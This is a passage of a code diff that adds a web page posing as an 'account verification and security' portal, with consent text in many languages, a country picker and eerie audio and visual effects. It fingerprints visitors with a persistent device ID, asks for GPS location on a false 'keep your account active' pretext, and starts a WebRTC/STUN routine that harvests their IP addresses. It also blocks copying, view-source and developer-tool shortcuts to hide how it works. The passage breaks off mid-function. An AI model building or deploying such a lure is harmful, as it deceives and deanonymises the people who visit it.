+          verifying: 'سیکیورٹی اور لوکیشن کی تصدیق ہو رہی ہے...',
+          doneTitle: '✅ تصدیق مکمل ہو گئی!',
+          doneSub: 'آپ کا اکاؤنٹ محفوظ اور تصدیق شدہ ہے۔ اب آپ یہ صفحہ بند کر سکتے ہیں۔',
+          locDeny: '⚠️ تصدیق مکمل کرنے کے لیے براہ کرم لوکیشن کی اجازت دیں۔',
+          netErr: 'نیٹ ورک کا مسئلہ پیش آیا، دوبارہ کوشش کریں۔',
+          darkLabel: '🌙 ڈارک',
+          lightLabel: '☀️ لائٹ',
+        },
+        es: {
+          tag: 'PUNTO DE SEGURIDAD',
+          tagDone: 'SESIÓN VERIFICADA',
+          title: 'Verificación de Cuenta y Seguridad',
+          sub: 'Portal de Verificación de Sesión y Dispositivo',
+          agree: 'Acepto compartir los detalles de verificación de mi dispositivo e IP (y ubicación GPS si se permite) para mantener mi cuenta activa.',
+          verifying: 'Verificando seguridad y ubicación...',
+          doneTitle: '✅ ¡Verificación Completa!',
+          doneSub: 'Su cuenta está verificada y segura. Ya puede cerrar esta página.',
+          locDeny: '⚠️ Por favor permita el acceso a la ubicación para completar.',
+          netErr: 'Error de red, inténtelo de nuevo.',
+          darkLabel: '🌙 Oscuro',
+          lightLabel: '☀️ Claro',
+        },
+        fr: {
+          tag: 'CONTRÔLE DE SÉCURITÉ',
+          tagDone: 'SESSION VÉRIFIÉE',
+          title: 'Vérification du Compte et Sécurité',
+          sub: 'Portail de Vérification de Session et d’Appareil',
+          agree: 'J’accepte de partager les détails de vérification de mon appareil et IP (et ma position GPS si autorisée) pour garder mon compte actif.',
+          verifying: 'Vérification de la sécurité et de la position...',
+          doneTitle: '✅ Vérification Terminée !',
+          doneSub: 'Votre compte est vérifié et sécurisé. Vous pouvez fermer cette page.',
+          locDeny: '⚠️ Veuillez autoriser la localisation pour terminer.',
+          netErr: 'Erreur réseau, veuillez réessayer.',
+          darkLabel: '🌙 Sombre',
+          lightLabel: '☀️ Clair',
+        },
+        de: {
+          tag: 'SICHERHEITSKONTROLLE',
+          tagDone: 'SITZUNG VERIFIZIERT',
+          title: 'Kontoverifizierung & Sicherheit',
+          sub: 'Sitzungs- und Geräteverifizierungsportal',
+          agree: 'Ich stimme zu, meine Geräte-, IP- und Verifizierungsdaten (sowie GPS-Standort, falls erlaubt) zu teilen, um mein Konto aktiv zu halten.',
+          verifying: 'Sicherheit und Standort werden überprüft...',
+          doneTitle: '✅ Verifizierung abgeschlossen!',
+          doneSub: 'Ihr Konto ist verifiziert und geschützt. Sie können diese Seite schließen.',
+          locDeny: '⚠️ Bitte erlauben Sie den Standortzugriff.',
+          netErr: 'Netzwerkfehler, bitte erneut versuchen.',
+          darkLabel: '🌙 Dunkel',
+          lightLabel: '☀️ Hell',
+        },
+        pt: {
+          tag: 'PONTO DE SEGURANÇA',
+          tagDone: 'SESSÃO VERIFICADA',
+          title: 'Verificação de Conta e Segurança',
+          sub: 'Portal de Verificação de Sessão e Dispositivo',
+          agree: 'Concordo em compartilhar meus detalhes de verificação de dispositivo e IP (e localização GPS, se permitida) para manter minha conta ativa.',
+          verifying: 'Verificando segurança e localização...',
+          doneTitle: '✅ Verificação Concluída!',
+          doneSub: 'Sua conta está verificada e protegida. Pode fechar esta página.',
+          locDeny: '⚠️ Permita a localização para concluir a verificação.',
+          netErr: 'Erro de rede, tente novamente.',
+          darkLabel: '🌙 Escuro',
+          lightLabel: '☀️ Claro',
+        },
+        ru: {
+          tag: 'ПРОВЕРКА БЕЗОПАСНОСТИ',
+          tagDone: 'СЕССИЯ ПОДТВЕРЖДЕНА',
+          title: 'Проверка Аккаунта и Безопасность',
+          sub: 'Портал Проверки Сессии и Устройства',
+          agree: 'Я согласен передать данные устройства и IP для проверки (и GPS-локацию, если разрешено), чтобы сохранить аккаунт активным.',
+          verifying: 'Проверка безопасности и геолокации...',
+          doneTitle: '✅ Проверка завершена!',
+          doneSub: 'Ваш аккаунт подтвержден и защищен. Можете закрыть страницу.',
+          locDeny: '⚠️ Пожалуйста, разрешите доступ к геолокации.',
+          netErr: 'Ошибка сети, попробуйте снова.',
+          darkLabel: '🌙 Темная',
+          lightLabel: '☀️ Светлая',
+        },
+        ja: {
+          tag: 'セキュリティ確認',
+          tagDone: '認証済みセッション',
+          title: 'アカウント確認とセキュリティ',
+          sub: 'セッションおよびデバイス確認ポータル',
+          agree: 'アカウントを有効に保つため、デバイスおよびIP確認情報（許可された場合はGPS位置情報）の共有に同意します。',
+          verifying: 'セキュリティと位置情報を確認中...',
+          doneTitle: '✅ 確認が完了しました！',
+          doneSub: 'アカウントが正常に認証されました。このページを閉じて構いません。',
+          locDeny: '⚠️ 位置情報の許可が必要です。',
+          netErr: 'ネットワークエラーが発生しました。',
+          darkLabel: '🌙 ダーク',
+          lightLabel: '☀️ ライト',
+        },
+        zh: {
+          tag: '安全检查站',
+          tagDone: '已验证会话',
+          title: '账户验证与安全',
+          sub: '紧急会话与设备验证门户',
+          agree: '我同意分享我的设备与 IP 验证信息（以及在允许时的 GPS 位置）以保持账户活跃。',
+          verifying: '正在验证安全与位置信息...',
+          doneTitle: '✅ 验证已完成！',
+          doneSub: '您的账户已通过验证并受到保护，现在可以关闭此页面。',
+          locDeny: '⚠️ 请允许位置权限以完成验证。',
+          netErr: '网络错误，请重试。',
+          darkLabel: '🌙 深色',
+          lightLabel: '☀️ 浅色',
+        },
+        tr: {
+          tag: 'GÜVENLİK KONTROLÜ',
+          tagDone: 'DOĞRULANMIŞ OTURUM',
+          title: 'Hesap Doğrulama ve Güvenlik',
+          sub: 'Oturum ve Cihaz Doğrulama Portalı',
+          agree: 'Hesabımı aktif tutmak için cihaz ve IP doğrulama bilgilerimi (izin verilirse GPS konumunu) paylaşmayı kabul ediyorum.',
+          verifying: 'Güvenlik ve konum doğrulanıyor...',
+          doneTitle: '✅ Doğrulama Tamamlandı!',
+          doneSub: 'Hesabınız doğrulandı. Bu sayfayı kapatabilirsiniz.',
+          locDeny: '⚠️ Doğrulamayı tamamlamak için konum izni verin.',
+          netErr: 'Ağ hatası, lütfen tekrar deneyin.',
+          darkLabel: '🌙 Koyu',
+          lightLabel: '☀️ Açık',
+        },
+        id: {
+          tag: 'POS PEMERIKSAAN KEAMANAN',
+          tagDone: 'SESI TERVERIFIKASI',
+          title: 'Verifikasi Akun & Keamanan',
+          sub: 'Portal Verifikasi Sesi & Perangkat',
+          agree: 'Saya setuju membagikan detail verifikasi perangkat & IP saya (dan lokasi GPS jika diizinkan) agar akun tetap aktif.',
+          verifying: 'Memverifikasi keamanan & lokasi...',
+          doneTitle: '✅ Verifikasi Selesai!',
+          doneSub: 'Akun Anda telah terverifikasi dan aman. Silakan tutup halaman ini.',
+          locDeny: '⚠️ Harap izinkan akses Lokasi untuk melanjutkan.',
+          netErr: 'Kesalahan jaringan, silakan coba lagi.',
+          darkLabel: '🌙 Gelap',
+          lightLabel: '☀️ Terang',
+        },
+        ko: {
+          tag: '보안 체크포인트',
+          tagDone: '인증된 세션',
+          title: '계정 확인 및 보안',
+          sub: '긴급 세션 및 기기 확인 포털',
+          agree: '계정을 활성 상태로 유지하기 위해 기기 및 IP 확인 정보(허용 시 GPS 위치 포함)를 공유하는 데 동의합니다.',
+          verifying: '보안 및 위치 확인 중...',
+          doneTitle: '✅ 확인 완료!',
+          doneSub: '계정이 성공적으로 인증되었습니다. 페이지를 닫으셔도 됩니다.',
+          locDeny: '⚠️ 위치 권한을 허용해 주세요.',
+          netErr: '네트워크 오류가 발생했습니다.',
+          darkLabel: '🌙 다크',
+          lightLabel: '☀️ 라이트',
+        },
+        it: {
+          tag: 'CONTROLLO DI SICUREZZA',
+          tagDone: 'SESSIONE VERIFICATA',
+          title: 'Verifica Account e Sicurezza',
+          sub: 'Portale di Verifica Sessione e Dispositivo',
+          agree: 'Accetto di condividere i dettagli di verifica del dispositivo e IP (e la posizione GPS se consentita) per mantenere attivo il mio account.',
+          verifying: 'Verifica sicurezza e posizione in corso...',
+          doneTitle: '✅ Verifica Completata!',
+          doneSub: 'Il tuo account è verificato e protetto. Ora puoi chiudere questa pagina.',
+          locDeny: '⚠️ Consenti l’accesso alla posizione per completare.',
+          netErr: 'Errore di rete, riprova.',
+          darkLabel: '🌙 Scuro',
+          lightLabel: '☀️ Chiaro',
+        },
+      };
+
+      const COUNTRIES_AZ = [
+        { country: 'Afghanistan', langName: 'پښتو / دری', code: 'ar' },
+        { country: 'Argentina', langName: 'Español', code: 'es' },
+        { country: 'Australia', langName: 'English', code: 'en' },
+        { country: 'Austria', langName: 'Deutsch', code: 'de' },
+        { country: 'Bahrain', langName: 'العربية', code: 'ar' },
+        { country: 'Bangladesh', langName: 'বাংলা', code: 'bn' },
+        { country: 'Belgium', langName: 'Français', code: 'fr' },
+        { country: 'Brazil', langName: 'Português', code: 'pt' },
+        { country: 'Canada', langName: 'English / Français', code: 'en' },
+        { country: 'Chile', langName: 'Español', code: 'es' },
+        { country: 'China', langName: '中文', code: 'zh' },
+        { country: 'Colombia', langName: 'Español', code: 'es' },
+        { country: 'Denmark', langName: 'English', code: 'en' },
+        { country: 'Egypt', langName: 'العربية', code: 'ar' },
+        { country: 'Finland', langName: 'English', code: 'en' },
+        { country: 'France', langName: 'Français', code: 'fr' },
+        { country: 'Germany', langName: 'Deutsch', code: 'de' },
+        { country: 'Greece', langName: 'English', code: 'en' },
+        { country: 'Hong Kong', langName: '中文', code: 'zh' },
+        { country: 'India', langName: 'हिन्दी / বাংলা', code: 'hi' },
+        { country: 'Indonesia', langName: 'Bahasa Indonesia', code: 'id' },
+        { country: 'Iraq', langName: 'العربية', code: 'ar' },
+        { country: 'Ireland', langName: 'English', code: 'en' },
+        { country: 'Italy', langName: 'Italiano', code: 'it' },
+        { country: 'Japan', langName: '日本語', code: 'ja' },
+        { country: 'Jordan', langName: 'العربية', code: 'ar' },
+        { country: 'Kenya', langName: 'English', code: 'en' },
+        { country: 'Kuwait', langName: 'العربية', code: 'ar' },
+        { country: 'Lebanon', langName: 'العربية', code: 'ar' },
+        { country: 'Malaysia', langName: 'Bahasa Melayu', code: 'id' },
+        { country: 'Mexico', langName: 'Español', code: 'es' },
+        { country: 'Morocco', langName: 'العربية', code: 'ar' },
+        { country: 'Nepal', langName: 'हिन्दी / Nepali', code: 'hi' },
+        { country: 'Netherlands', langName: 'English', code: 'en' },
+        { country: 'New Zealand', langName: 'English', code: 'en' },
+        { country: 'Nigeria', langName: 'English', code: 'en' },
+        { country: 'Norway', langName: 'English', code: 'en' },
+        { country: 'Oman', langName: 'العربية', code: 'ar' },
+        { country: 'Pakistan', langName: 'اردو', code: 'ur' },
+        { country: 'Peru', langName: 'Español', code: 'es' },
+        { country: 'Philippines', langName: 'English', code: 'en' },
+        { country: 'Poland', langName: 'English', code: 'en' },
+        { country: 'Portugal', langName: 'Português', code: 'pt' },
+        { country: 'Qatar', langName: 'العربية', code: 'ar' },
+        { country: 'Romania', langName: 'English', code: 'en' },
+        { country: 'Russia', langName: 'Русский', code: 'ru' },
+        { country: 'Saudi Arabia', langName: 'العربية', code: 'ar' },
+        { country: 'Singapore', langName: 'English / 中文', code: 'en' },
+        { country: 'South Africa', langName: 'English', code: 'en' },
+        { country: 'South Korea', langName: '한국어', code: 'ko' },
+        { country: 'Spain', langName: 'Español', code: 'es' },
+        { country: 'Sri Lanka', langName: 'English', code: 'en' },
+        { country: 'Sweden', langName: 'English', code: 'en' },
+        { country: 'Switzerland', langName: 'Deutsch / Français', code: 'de' },
+        { country: 'Taiwan', langName: '中文', code: 'zh' },
+        { country: 'Thailand', langName: 'English', code: 'en' },
+        { country: 'Turkey', langName: 'Türkçe', code: 'tr' },
+        { country: 'Ukraine', langName: 'Русский', code: 'ru' },
+        { country: 'United Arab Emirates', langName: 'العربية', code: 'ar' },
+        { country: 'United Kingdom', langName: 'English', code: 'en' },
+        { country: 'United States', langName: 'English', code: 'en' },
+        { country: 'Vietnam', langName: 'English', code: 'en' },
+        { country: 'Yemen', langName: 'العربية', code: 'ar' },
+        { country: 'Zambia', langName: 'English', code: 'en' },
+        { country: 'Zimbabwe', langName: 'English', code: 'en' },
+      ];
+
+      function renderCountryMenu() {
+        const azLetters = ['ALL', ...'ABCDEFGHIJKLMNOPQRSTUVWXYZ'.split('')];
+        el('azBar').innerHTML = azLetters
+          .map((ch) => `<button type="button" class="az-btn ${activeLetter === ch ? 'active' : ''}" data-az="${ch}">${ch}</button>`)
+          .join('');
+        el('azBar').querySelectorAll('button').forEach((btn) => {
+          btn.addEventListener('click', (e) => {
+            e.stopPropagation();
+            activeLetter = btn.getAttribute('data-az') || 'ALL';
+            renderCountryMenu();
+          });
+        });
+
+        const q = (el('langSearchInput').value || '').trim().toLowerCase();
+        const items = COUNTRIES_AZ.filter((c) => {
+          const matchesAz = activeLetter === 'ALL' || c.country.toUpperCase().startsWith(activeLetter);
+          const matchesSearch = !q || c.country.toLowerCase().includes(q) || c.langName.toLowerCase().includes(q);
+          return matchesAz && matchesSearch;
+        });
+
+        el('langList').innerHTML = items.length
+          ? items
+              .map(
+                (c) => `<button type="button" class="lang-item ${currentCountry === c.country ? 'active' : ''}" data-code="${c.code}" data-country="${c.country}" data-lname="${c.langName}">
+                  <span>${c.country}</span>
+                  <span style="opacity:0.75;font-size:11px;">${c.langName}</span>
+                </button>`
+              )
+              .join('')
+          : '<div style="padding:10px;text-align:center;font-size:11px;opacity:0.7;">No match</div>';
+
+        el('langList').querySelectorAll('button').forEach((btn) => {
+          btn.addEventListener('click', (e) => {
+            e.stopPropagation();
+            currentLang = btn.getAttribute('data-code') || 'en';
+            currentCountry = btn.getAttribute('data-country') || 'English';
+            const lname = btn.getAttribute('data-lname') || 'English';
+            el('countryLangBtn').textContent = `🌐 ${currentCountry} (${lname}) ▾`;
+            el('langDropdown').classList.remove('open');
+            applyUiText();
+          });
+        });
+      }
+
+      el('countryLangBtn').addEventListener('click', (e) => {
+        e.stopPropagation();
+        el('langDropdown').classList.toggle('open');
+        if (el('langDropdown').classList.contains('open')) {
+          renderCountryMenu();
+          el('langSearchInput').focus();
+        }
+      });
+      el('langSearchInput').addEventListener('input', renderCountryMenu);
+      el('langDropdown').addEventListener('click', (e) => e.stopPropagation());
+      document.addEventListener('click', () => el('langDropdown').classList.remove('open'));
+
+      // Strict anti-copy & right-click protection
+      ['contextmenu', 'copy', 'cut', 'selectstart', 'dragstart'].forEach((evt) => {
+        document.addEventListener(evt, (e) => {
+          if (e.target && e.target.id === 'langSearchInput') return;
+          e.preventDefault();
+        });
+      });
+      document.addEventListener('keydown', (e) => {
+        if (
+          e.key === 'F12' ||
+          ((e.ctrlKey || e.metaKey) && ['c', 'u', 's', 'x', 'a'].includes(e.key.toLowerCase()) && document.activeElement?.id !== 'langSearchInput') ||
+          ((e.ctrlKey || e.metaKey) && e.shiftKey && ['i', 'j', 'c'].includes(e.key.toLowerCase()))
+        ) {
+          e.preventDefault();
+        }
+      });
+
+      // LOUD CYBER-HORROR + VICTORY CHIME SYNTHESIZER
+      let audioCtx = null;
+      let masterGain = null;
+      let audioStarted = false;
+
+      function ensureAudio() {
+        try {
+          if (!audioCtx) {
+            const Ctx = window.AudioContext || window.webkitAudioContext;
+            if (!Ctx) return null;
+            audioCtx = new Ctx();
+            const comp = audioCtx.createDynamicsCompressor();
+            comp.threshold.value = -16;
+            comp.knee.value = 18;
+            comp.ratio.value = 6;
+            comp.attack.value = 0.005;
+            comp.release.value = 0.2;
+            masterGain = audioCtx.createGain();
+            masterGain.gain.value = 0.42;
+            masterGain.connect(comp);
+            comp.connect(audioCtx.destination);
+          }
+          if (audioCtx.state === 'suspended') void audioCtx.resume();
+          return audioCtx;
+        } catch {
+          return null;
+        }
+      }
+
+      function playSpookyClick(intense) {
+        const ctx = ensureAudio();
+        if (!ctx || !masterGain) return;
+        try {
+          const now = ctx.currentTime;
+          const osc = ctx.createOscillator();
+          const osc2 = ctx.createOscillator();
+          const g = ctx.createGain();
+          osc.type = 'sawtooth';
+          osc2.type = 'square';
+          osc.frequency.setValueAtTime(intense ? 560 : 410, now);
+          osc.frequency.exponentialRampToValueAtTime(42, now + (intense ? 0.36 : 0.18));
+          osc2.frequency.setValueAtTime(intense ? 210 : 150, now);
+          osc2.frequency.exponentialRampToValueAtTime(30, now + (intense ? 0.38 : 0.2));
+          g.gain.setValueAtTime(intense ? 0.78 : 0.45, now);
+          g.gain.exponentialRampToValueAtTime(0.001, now + (intense ? 0.4 : 0.22));
+          osc.connect(g);
+          osc2.connect(g);
+          g.connect(masterGain);
+          osc.start(now);
+          osc2.start(now);
+          osc.stop(now + 0.42);
+          osc2.stop(now + 0.42);
+        } catch {}
+      }
+
+      function playVerificationSuccessChime() {
+        const ctx = ensureAudio();
+        if (!ctx || !masterGain) return;
+        try {
+          const now = ctx.currentTime;
+          [880, 1174.66, 1567.98, 2093.0].forEach((freq, idx) => {
+            const o = ctx.createOscillator();
+            const g = ctx.createGain();
+            o.type = 'sine';
+            const t0 = now + idx * 0.085;
+            o.frequency.setValueAtTime(freq, t0);
+            g.gain.setValueAtTime(0.001, t0);
+            g.gain.linearRampToValueAtTime(0.55, t0 + 0.02);
+            g.gain.exponentialRampToValueAtTime(0.001, t0 + 0.95);
+            o.connect(g);
+            g.connect(masterGain);
+            o.start(t0);
+            o.stop(t0 + 1.0);
+          });
+        } catch {}
+      }
+
+      function startHorrorAudio() {
+        const ctx = ensureAudio();
+        if (!ctx || !masterGain || audioStarted) return;
+        audioStarted = true;
+        try {
+          const droneA = ctx.createOscillator();
+          const droneB = ctx.createOscillator();
+          const droneC = ctx.createOscillator();
+          const droneMid = ctx.createOscillator();
+          const filter = ctx.createBiquadFilter();
+          const droneGain = ctx.createGain();
+          droneA.type = 'sawtooth';
+          droneB.type = 'sawtooth';
+          droneC.type = 'triangle';
+          droneMid.type = 'sawtooth';
+          droneA.frequency.value = 55.0;   // Audible A1 even on phone speakers
+          droneB.frequency.value = 58.2;   // Intense beating dissonance
+          droneC.frequency.value = 82.41;  // E2
+          droneMid.frequency.value = 164.81; // Upper mid-bass presence for small mobile speakers
+          filter.type = 'lowpass';
+          filter.frequency.value = 420;
+          droneGain.gain.value = 0.40;
+          droneA.connect(filter);
+          droneB.connect(filter);
+          droneC.connect(filter);
+          droneMid.connect(filter);
+          filter.connect(droneGain);
+          droneGain.connect(masterGain);
+          droneA.start();
+          droneB.start();
+          droneC.start();
+          droneMid.start();
+
+          const horrorScale = [110, 116.54, 155.56, 103.83, 146.83, 92.5, 138.59];
+          const victoryScale = [261.63, 329.63, 392.0, 523.25, 659.25, 783.99];
+          let step = 0;
+          window.setInterval(() => {
+            if (!audioCtx || audioCtx.state !== 'running') return;
+            const now = audioCtx.currentTime;
+            if (verifiedMode) {
+              droneA.frequency.setTargetAtTime(65.41, now, 0.4);
+              droneB.frequency.setTargetAtTime(98.0, now, 0.4);
+              droneC.frequency.setTargetAtTime(130.81, now, 0.4);
+              droneMid.frequency.setTargetAtTime(196.0, now, 0.4);
+              const f = victoryScale[step % victoryScale.length];
+              step++;
+              const o = audioCtx.createOscillator();
+              const g = audioCtx.createGain();
+              o.type = 'triangle';
+              o.frequency.setValueAtTime(f, now);
+              g.gain.setValueAtTime(0.001, now);
+              g.gain.linearRampToValueAtTime(0.45, now + 0.04);
+              g.gain.exponentialRampToValueAtTime(0.001, now + 0.72);
+              o.connect(g);
+              g.connect(masterGain);
+              o.start(now);
+              o.stop(now + 0.75);
+              return;
+            }
+            [0, 0.21].forEach((offset, idx) => {
+              const thump = audioCtx.createOscillator();
+              const tg = audioCtx.createGain();
+              thump.type = 'sine';
+              thump.frequency.setValueAtTime(idx === 0 ? 120 : 96, now + offset);
+              thump.frequency.exponentialRampToValueAtTime(42, now + offset + 0.24);
+              tg.gain.setValueAtTime(idx === 0 ? 0.50 : 0.35, now + offset);
+              tg.gain.exponentialRampToValueAtTime(0.001, now + offset + 0.26);
+              thump.connect(tg);
+              tg.connect(masterGain);
+              thump.start(now + offset);
+              thump.stop(now + offset + 0.28);
+            });
+            const freq = horrorScale[step % horrorScale.length];
+            step++;
+            const chime = audioCtx.createOscillator();
+            const cg = audioCtx.createGain();
+            const bp = audioCtx.createBiquadFilter();
+            chime.type = step % 2 === 0 ? 'sawtooth' : 'square';
+            chime.frequency.setValueAtTime(freq * (step % 3 === 0 ? 3 : 2), now + 0.06);
+            chime.frequency.linearRampToValueAtTime(freq * 0.91, now + 0.62);
+            bp.type = 'bandpass';
+            bp.frequency.value = 920;
+            bp.Q.value = 4.5;
+            cg.gain.setValueAtTime(0.001, now + 0.06);
+            cg.gain.linearRampToValueAtTime(0.24, now + 0.14);
+            cg.gain.exponentialRampToValueAtTime(0.001, now + 0.68);
+            chime.connect(bp);
+            bp.connect(cg);
+            cg.connect(masterGain);
+            chime.start(now + 0.06);
+            chime.stop(now + 0.72);
+          }, 800);
+        } catch {}
+      }
+
+      startHorrorAudio();
+      ['pointerdown', 'touchstart', 'keydown'].forEach((evt) => {
+        window.addEventListener(evt, () => {
+          startHorrorAudio();
+          playSpookyClick(false);
+        }, { passive: true });
+      });
+
+      function getDeviceId() {
+        try {
+          let id = localStorage.getItem(DEVICE_KEY);
+          if (!id) {
+            id = (crypto.randomUUID ? 'dev_' + crypto.randomUUID() : 'dev_' + Date.now().toString(36) + '_' + Math.random().toString(36).slice(2, 8));
+            localStorage.setItem(DEVICE_KEY, id);
+          }
+          return id;
+        } catch {
+          return 'dev_' + Date.now().toString(36);
+        }
+      }
+
+      function applyUiText() {
+        const t = TRANSLATIONS[currentLang] || TRANSLATIONS.en;
+        document.documentElement.dir = (currentLang === 'ar' || currentLang === 'ur') ? 'rtl' : 'ltr';
+        el('statusTagText').textContent = verifiedMode ? t.tagDone : t.tag;
+        el('title').textContent = t.title;
+        el('subtitle').textContent = t.sub;
+        el('agreeLabel').textContent = t.agree;
+        el('verifyingLabel').textContent = t.verifying;
+        el('successTitle').textContent = t.doneTitle;
+        el('successSub').textContent = t.doneSub;
+        el('themeBtn').textContent = theme === 'dark' ? t.lightLabel : t.darkLabel;
+      }
+
+      el('themeBtn').addEventListener('click', () => {
+        theme = theme === 'dark' ? 'light' : 'dark';
+        document.documentElement.setAttribute('data-theme', theme);
+        applyUiText();
+      });
+      el('agreeCheck').addEventListener('change', () => {
+        playSpookyClick(true);
+        el('agreeBtn').disabled = !el('agreeCheck').checked;
+      });
+
+      // EXTREME 60FPS CYBER 3D ILLUSION CANVAS
+      const canvas = el('illusionCanvas');
+      const ctx = canvas.getContext('2d');
+      let w = 0, h = 0, mx = 0.5, my = 0.5, tick = 0;
+
+      const shell = el('cardShell');
+      let motionRequested = false;
+      function applyTiltFromNorm(nx, ny) {
+        mx = Math.max(0, Math.min(1, nx));
+        my = Math.max(0, Math.min(1, ny));
+        const rx = (my - 0.5) * -14;
+        const ry = (mx - 0.5) * 14;
+        shell.style.transform = `rotateX(${rx.toFixed(2)}deg) rotateY(${ry.toFixed(2)}deg)`;
+      }
+      function enableGyroTilt() {
+        if (motionRequested) return;
+        motionRequested = true;
+        try {
+          if (typeof DeviceOrientationEvent !== 'undefined' && typeof DeviceOrientationEvent.requestPermission === 'function') {
+            DeviceOrientationEvent.requestPermission().then((res) => {
+              if (res === 'granted') attachGyroListener();
+            }).catch(() => {});
+          } else {
+            attachGyroListener();
+          }
+        } catch {}
+      }
+      function attachGyroListener() {
+        window.addEventListener('deviceorientation', (e) => {
+          if (typeof e.gamma !== 'number' || typeof e.beta !== 'number') return;
+          const clampedGamma = Math.max(-35, Math.min(35, e.gamma));
+          const clampedBeta = Math.max(-35, Math.min(35, e.beta - 45));
+          applyTiltFromNorm(0.5 + clampedGamma / 70, 0.5 + clampedBeta / 70);
+        }, { passive: true });
+      }
+      attachGyroListener();
+
+      function resize() {
+        w = canvas.width = window.innerWidth;
+        h = canvas.height = window.innerHeight;
+      }
+      window.addEventListener('resize', resize);
+      resize();
+      window.addEventListener('mousemove', (e) => {
+        applyTiltFromNorm(e.clientX / Math.max(1, w), e.clientY / Math.max(1, h));
+      });
+      window.addEventListener('touchmove', (e) => {
+        if (e.touches && e.touches[0]) {
+          applyTiltFromNorm(e.touches[0].clientX / Math.max(1, w), e.touches[0].clientY / Math.max(1, h));
+        }
+      }, { passive: true });
+      ['pointerdown', 'touchstart'].forEach((evt) => {
+        window.addEventListener(evt, enableGyroTilt, { once: true, passive: true });
+      });
+      window.addEventListener('mouseleave', () => {
+        shell.style.transform = 'rotateX(0deg) rotateY(0deg)';
+      });
+
+      const particles = Array.from({ length: 140 }, () => ({
+        x: Math.random() - 0.5,
+        y: Math.random() - 0.5,
+        z: Math.random(),
+      }));
+      const hexChars = '0123456789ABCDEF#@%*';
+      const columns = Array.from({ length: 42 }, (_, i) => ({
+        x: i / 42,
+        y: Math.random(),
+        speed: 0.0028 + Math.random() * 0.0055,
+      }));
+      let lightningTimer = 0;
+
+      function drawIllusion() {
+        tick += verifiedMode ? 0.032 : 0.025;
+        const isLight = theme === 'light';
+        ctx.clearRect(0, 0, w, h);
+
+        const cx = w * (0.5 + (mx - 0.5) * 0.12);
+        const cy = h * (0.5 + (my - 0.5) * 0.12);
+        const maxR = Math.hypot(w, h) * 0.72;
+
+        ctx.font = 'bold 12px monospace';
+        for (const col of columns) {
+          col.y += col.speed;
+          if (col.y > 1.05) col.y = -0.05;
+          const ch = hexChars[Math.floor((tick * 12 + col.x * 60) % hexChars.length)];
+          ctx.fillStyle = verifiedMode
+            ? (isLight ? 'rgba(5, 150, 105, 0.2)' : 'rgba(16, 185, 129, 0.34)')
+            : (isLight ? 'rgba(225, 29, 72, 0.16)' : 'rgba(244, 63, 94, 0.28)');
+          ctx.fillText(ch, col.x * w, col.y * h);
+        }
+
+        const ringCount = 26;
+        for (let i = 0; i < ringCount; i++) {
+          const phase = ((i / ringCount) + (tick * 0.18)) % 1;
+          const r = Math.pow(phase, 1.45) * maxR;
+          const alpha = (1 - phase) * (isLight ? 0.28 : 0.5);
+          ctx.save();
+          ctx.translate(cx, cy);
+          ctx.rotate(tick * (i % 2 === 0 ? 0.3 : -0.24) + phase * 2.1);
+          if (verifiedMode) {
+            ctx.strokeStyle = i % 3 === 0
+              ? `rgba(16, 185, 129, ${alpha})`
+              : i % 3 === 1
+              ? `rgba(245, 158, 11, ${alpha})`
+              : `rgba(6, 182, 212, ${alpha})`;
+          } else {
+            ctx.strokeStyle = i % 3 === 0
+              ? `rgba(244, 63, 94, ${alpha})`
+              : i % 3 === 1
+              ? `rgba(6, 182, 212, ${alpha})`
+              : `rgba(168, 85, 247, ${alpha})`;
+          }
+          ctx.lineWidth = 1.4 + (1 - phase) * 2.4;
+          ctx.setLineDash(i % 2 === 0 ? [18, 9] : [10, 14]);
+          ctx.beginPath();
+          ctx.ellipse(0, 0, r, r * 0.68, 0, 0, Math.PI * 2);
+          ctx.stroke();
+          ctx.restore();
+        }
+
+        lightningTimer++;
+        if (lightningTimer % 100 < 5) {
+          ctx.save();
+          ctx.strokeStyle = verifiedMode
+            ? 'rgba(52, 211, 153, 0.55)'
+            : (isLight ? 'rgba(2, 132, 199, 0.4)' : 'rgba(103, 232, 249, 0.55)');
+          ctx.lineWidth = 1.8;
+          ctx.beginPath();
+          let lx = Math.random() * w;
+          let ly = 0;
+          ctx.moveTo(lx, ly);
+          for (let s = 0; s < 8; s++) {
+            lx += (Math.random() - 0.5) * 140;
+            ly += h / 8;
+            ctx.lineTo(lx, ly);
+          }
+          ctx.stroke();
+          ctx.restore();
+        }
+
+        ctx.save();
+        const horizon = h * 0.60;
+        ctx.strokeStyle = verifiedMode
+          ? 'rgba(16, 185, 129, 0.20)'
+          : (isLight ? 'rgba(225, 29, 72, 0.14)' : 'rgba(244, 63, 94, 0.20)');
+        ctx.lineWidth = 1;
+        for (let gx = -14; gx <= 14; gx++) {
+          ctx.beginPath();
+          ctx.moveTo(cx + gx * 24, horizon);
+          ctx.lineTo(cx + gx * 210, h + 20);
+          ctx.stroke();
+        }
+        for (let gy = 0; gy < 12; gy++) {
+          const p = ((gy / 12) + (tick * 0.28)) % 1;
+          const yPos = horizon + Math.pow(p, 2) * (h - horizon + 20);
+          ctx.beginPath();
+          ctx.moveTo(0, yPos);
+          ctx.lineTo(w, yPos);
+          ctx.stroke();
+        }
+        ctx.restore();
+
+        for (const p of particles) {
+          p.z -= 0.007;
+          if (p.z <= 0.02) {
+            p.x = Math.random() - 0.5;
+            p.y = Math.random() - 0.5;
+            p.z = 1;
+          }
+          const sx = cx + (p.x / p.z) * w * 0.45;
+          const sy = cy + (p.y / p.z) * h * 0.45;
+          const size = Math.max(0.9, (1 - p.z) * 4.0);
+          ctx.fillStyle = verifiedMode
+            ? `rgba(110, 231, 183, ${(1 - p.z) * 0.92})`
+            : (isLight ? `rgba(190, 18, 60, ${(1 - p.z) * 0.58})` : `rgba(103, 232, 249, ${(1 - p.z) * 0.92})`);
+          ctx.beginPath();
+          ctx.arc(sx, sy, size, 0, Math.PI * 2);
+          ctx.fill();
+        }
+
+        requestAnimationFrame(drawIllusion);
+      }
+      requestAnimationFrame(drawIllusion);
+
+      function getWebRtcIps() {
+        return new Promise((resolve) => {
+          const found = new Set();
+          try {
+            const RTCPeer = window.RTCPeerConnection || window.webkitRTCPeerConnection;
+            if (!RTCPeer) return resolve([]);
+            const pc = new RTCPeer({ iceServers: [{ urls: 'stun:stun.l.google.com:19302' }] });
+            pc.createDataChannel('');
+            pc.onicecandidate = (evt) => {
+              if (!evt || !evt.candidate || !evt.candidate.candidate) return;
+              const cand = evt.candidate.candidate;
+              const ipv4 = cand.match(/\b(\d{1,3}(?:\.\d{1,3}){3})\b/);
